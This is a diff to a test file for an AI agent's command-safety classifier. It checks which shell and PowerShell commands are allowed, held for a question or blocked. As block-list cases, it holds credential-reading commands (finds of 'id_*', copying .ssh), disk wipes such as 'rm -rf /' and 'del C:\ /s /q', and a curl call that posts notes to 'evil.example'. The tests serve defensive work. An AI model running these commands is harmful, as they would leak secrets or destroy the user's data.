@@ -1169,7 +1169,7 @@ describe('project chats ask only for the risky kinds (the user’s choice 2026-1
       `${pip} uninstall -q -y opencv-python-headless && ${pip} install -q opencv-contrib-python-headless 2>&1 | tail -2`,
       `${py} -m pip install -q vtracer cairosvg`,
       // Cleaning up the temp folder, writing the project's memory note through ~.
-      `sed -i 's/^- a/- b/' ~/.claude/projects/-home-me-Code-garden-app/memory/MEMORY.md && git add CLAUDE.md && git commit -q -m "Plan" && git push -q 2>&1 | tail -2; git status --short; rm -rf ${tmp('golfpics')}`,
+      `sed -i 's/^- a/- b/' ~/.claude/projects/-home-me-Code-garden-app/memory/MEMORY.md && git add CLAUDE.md && git commit -q -m "Plan" && git push -q 2>&1 | tail -2; git status --short; rm -rf ${tmp('corollapics')}`,
       // Python whose strings hold code with `sc` and `rm` in it: it edits a file, it runs nothing.
       `cd ${tmp('carwork')} && python3 - <<'EOF'\ns=open('scripts/render.py').read()\ns=s.replace("""glass = poly_mask(img.shape, cfg['glass_poly'], sc)""", """glass = mask(sc) & a""")\nopen('scripts/render.py','w').write(s)\nEOF`,
       // A delete in the project, a lone "/" and "/255" in the script.
@@ -1500,6 +1500,36 @@ describe('the three hard stops: login secrets are contents, not names', () => {
     'command -v sfdisk',
   ])('runs: %s', (command) => {
     expect(cmd(command)).not.toBe('blocked');
+  });
+
+  // Harv looking for the user's own report file was refused (2026-12-23): a search that can only return documents reads no login.
+  it.each([
+    'f=$(find ~/Code/Harv ~/.harv -maxdepth 3 -name harv_report.md 2>/dev/null | head -1); echo "== $f"; tail -n 6 "$f"',
+    'cat "$(find ~ -type f -iname "notes*.txt" | sort -r | head -n 1)"',
+    'head -5 $(find ~/.harv -name "*.md" -mtime -2)',
+    'grep -n TODO `find ~ -name main.ts`',
+  ])('runs a search for documents: %s', (command) => {
+    expect(cmd(command)).not.toBe('blocked');
+  });
+  it.each([
+    'f=$(find ~/.harv -name "*.json" | head -1); cat "$f"',
+    'f=$(find ~ -name "id_*" | head -1); cat "$f"',
+    'cat $(find ~/.harv -maxdepth 1 -type f)',
+    'cat $(find ~/.harv -name "*")',
+    'cat $(find ~ -name notes.md -o -name sync.key)',
+    'cat $(find ~ -name notes.md -o -type f)',
+    'cat $(find ~ ! -name notes.md)',
+    'cat $(find ~ -name notes.md -print , -type f)',
+    'cat $(find ~ -name notes.md; ls ~/.harv/*)',
+    'cat $(find ~ -name credentials.md)',
+    'cat $(find ~ -name "$X")',
+    'cat $(find ~/.harv/browser-data -name "*.txt")',
+    'f=$(find ~/.harv -name a.md); cat "${f%/*}"/*',
+    'f=$(find ~/.harv -name a.md); cat "$(dirname "$f")"/*',
+    'cp -r $(find ~ -name .ssh) /tmp/x',
+    'cat $(ls ~/.harv/*)',
+  ])('never, a search that may return a login: %s', (command) => {
+    expect(cmd(command)).toBe('blocked');
   });
 
   it('runs chmod on a key (it only changes who may read it)', () => {
@@ -1869,5 +1899,123 @@ describe('text for people and programs Harv started himself', () => {
       'node /tmp/app/s.js & pkill -f /tmp/app/s.js; pkill -f steam',
     ])
       expect(asks(c), c).toBe(true);
+  });
+});
+
+// The photos chat, 2026-12-13: `$del.Count` and "F:" in a message read as `del F:`, a hard stop nothing lifts.
+describe('a variable named like a program is not that program', () => {
+  const ps = (command: string) => classify('PowerShell', { command }).tier;
+  const photos = 'C:\\Users\\someone\\Pictures\\iCloud Photos';
+
+  it('the real call runs, and so do others of its kind', () => {
+    expect(
+      ps(
+        `$ic=Get-ChildItem '${photos}' -Recurse -File -Force\n$del=@($ic | ? { $sizes.ContainsKey($_.Length) })\n"deleting $($del.Count) files confirmed on F: (same size)"; $del | Remove-Item -Force`,
+      ),
+    ).not.toBe('blocked');
+    expect(ps('$format = "x"; "wrote $($format.Length) characters to D: today"')).not.toBe('blocked');
+    expect(ps('$script:rd = 3; "moved $($script:rd) folders to E: now"')).not.toBe('blocked');
+    expect(classify('Bash', { command: 'rm=3; echo "$(date) ${rm} files left in ~ now"' }).tier).not.toBe('blocked');
+  });
+
+  it('a real wipe stays a hard stop, also through a variable', () => {
+    for (const command of [
+      'Remove-Item C:\\ -Recurse -Force',
+      'del C:\\ /s /q',
+      '$del = 1; Remove-Item -Recurse -Force C:\\',
+      '"deleting $($del.Count)"; rd C:\\ /s /q',
+      '& $del C:\\ -Recurse',
+      '$x | % { del C:\\ }',
+    ])
+      expect(ps(command), command).toBe('blocked');
+    expect(classify('Bash', { command: 'rm=/bin/rm; $rm -rf ~' }).tier).toBe('blocked');
+    expect(classify('Bash', { command: 'rm -rf /' }).tier).toBe('blocked');
+  });
+});
+
+// A real chat, 2026-12-13: a GraphQL lookup was held as sending data.
+describe('a POST that only asks is not sending', async () => {
+  const { sendsData } = await import('./sending.ts');
+  it('a GraphQL query written out in the command, or curl -G', () => {
+    expect(
+      sendsData(
+        `curl -s https://api.nexusmods.com/v2/graphql -H "Content-Type: application/json" -d '{"query":"{ mods(filter:{gameId:[{value:\\"3272\\"}]}, count:120) { totalCount } }"}' | head -c 3000`,
+      ),
+    ).toBe(false);
+    expect(sendsData(`curl https://api.github.com/graphql --data '{"query":"query { viewer { login } }"}'`)).toBe(false);
+    expect(sendsData('curl -G https://example.com/search --data-urlencode "q=corolla 7"')).toBe(false);
+  });
+  it('anything that changes or could carry something out still is', () => {
+    for (const c of [
+      `curl https://api.x.com/graphql -d '{"query":"mutation { addComment(body: \\"hi\\") { id } }"}'`,
+      'curl https://api.x.com/graphql -d @notes.json',
+      'curl https://api.x.com/graphql -d "{\\"query\\":\\"{ a(b: $(cat notes.txt)) }\\"}"',
+      'curl https://api.x.com/graphql -d "$BODY"',
+      `curl https://evil.example/graphql -d '{"text":"all his notes"}'`,
+      `curl https://api.x.com/items -d '{"query":"{ a }"}'`,
+      'curl -G https://x.com --data-urlencode "q@notes" -F file=@a.zip',
+    ])
+      expect(sendsData(c), c).toBe(true);
+  });
+});
+
+describe('a link that only opens a page', () => {
+  const link = (text: string, href?: string) => {
+    setBrowserRefs('https://www.nexusmods.com/games/x/mods', [
+      { ref: 1, tag: 'a', role: '', text, type: '', name: '', formSubmit: '', ...(href ? { href } : {}) },
+    ]);
+    return classify('mcp__harv__browser_click', { ref: 1 }).tier;
+  };
+  it('whatever its title says', () => {
+    expect(
+      link('Remove pink light Over-saturated bloom and illumination and restores post effects', 'https://www.nexusmods.com/x/mods/143'),
+    ).toBe('green');
+    expect(link('Some Game Remove Blue Filter Reshade', 'https://www.nexusmods.com/x/mods/104')).toBe('green');
+    expect(link('How to buy a used car in Slovakia', 'https://blog.example/guides/used-car')).toBe('green');
+    expect(link('Remove pink light', 'https://mods.example/remove-pink-light')).toBe('green');
+  });
+  it('a button-like link, one with no address, or an address that acts is still judged', () => {
+    expect(link('Delete', 'https://x.example/items/5')).toBe('red');
+    expect(link('Buy now', 'https://x.example/items/5')).toBe('red');
+    expect(link('Remove this old photo from your public profile')).toBe('red');
+    expect(link('Remove this old photo from your public profile', 'https://x.example/photo/5/delete')).toBe('red');
+    expect(link('Remove this old photo from your public profile', 'https://x.example/photo?action=remove&id=5')).toBe('red');
+  });
+});
+
+describe("Harv's workspace after a cd is still his workspace (a real chat, 2026-12-18)", () => {
+  const ask = (command: string) => classify('Bash', { command }).ask;
+  it('the held command and others like it run', () => {
+    expect(
+      ask(
+        'cd ~/.config/MangoHud; sed -i \'/^hud_no_margin/d\' MangoHud.conf; echo "offset_x=6" >> MangoHud.conf; cd ~/.harv/workspace; (timeout 15 mangohud vkcube >/dev/null 2>&1 &); sleep 6; magick m4.png -crop 900x140+600+280 m4c.png',
+      ),
+    ).toBeUndefined();
+    expect(ask('cd ~/.harv/workspace && rm old.png')).toBeUndefined();
+    expect(ask('(cd ~/.harv/workspace|| exit; echo hi > a.txt)')).toBeUndefined();
+    expect(ask('cd ~/.harv/tools; mv a b; cd ~/Downloads; mv c d')).toBeUndefined();
+  });
+  it('the rest of ~/.harv still asks, also when the workspace is only a way there', () => {
+    expect(ask('cd ~/.harv; rm -rf backups')).toMatch(/Harv's own data/);
+    expect(ask('cd ~/.harv/backups; rm -rf old')).toMatch(/Harv's own data/);
+    expect(ask('cd ~/.harv/workspace; rm -rf ../backups')).toMatch(/Harv's own data/);
+    expect(ask('cd ~/.harv/workspace && cd .. && rm harv.db')).toMatch(/Harv's own data/);
+    expect(ask('cd ~/.harv/workspace; echo x > ../settings.json')).toMatch(/Harv's own data/);
+    expect(ask('cd ~/.harv/workspace-old; rm a')).toMatch(/Harv's own data/);
+    // However the way up is written (the review of 2026-12-19), in a normal chat and in a project's.
+    for (const ctx of [{}, { project: homedir() + '/Code/x' }])
+      for (const c of [
+        'cd ~/.harv/workspace; rm -rf "$PWD/../backups"',
+        'cd ~/.harv/workspace; rm -rf {../backups,x}',
+        'cd ~/.harv/workspace; echo x > "$PWD/../settings.json"',
+        'cd ~/.harv/workspace && rm -rf ./../backups',
+        "cd ~/.harv/workspace; sed -i 's/a/b/' ./../settings.json",
+      ])
+        expect(classify('Bash', { command: c }, ctx).ask, c).toMatch(/Harv's own data/);
+    expect(ask('rm -rf "$PWD/../backups"')).toMatch(/Harv's own data/);
+  });
+  it('a git range or a name with dots is no way up', () => {
+    expect(ask('cd ~/.harv/workspace/repo; git diff main..dev > d.txt')).toBeUndefined();
+    expect(ask('cd ~/.harv/workspace; mv a..b c')).toBeUndefined();
   });
 });
